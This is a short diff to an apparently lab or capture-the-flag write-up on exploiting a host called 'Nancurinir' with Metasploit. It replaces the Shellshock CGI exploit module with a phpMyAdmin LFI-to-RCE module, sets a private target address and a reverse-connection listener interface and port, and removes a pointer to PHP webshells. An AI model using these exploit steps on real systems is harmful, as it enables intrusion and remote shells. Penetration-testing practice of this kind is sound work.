@@ -19,11 +19,10 @@
 ***
 
 ## Exploiting Nancurinir via Metasploit:
-* Use the exploit: `use exploit/multi/http/apache_mod_cgi_bash_env_exec`
+* Use the exploit: `exploit/multi/http/phpmyadmin_lfi_rce`
 
 #### Options:
 RHOST: `set RHOST 10.0.5.32`
 LHOST: `set LHOST wg0`
 LPORT: `set LPORT 80`
 
-/usr/share/webshells/php/*.php
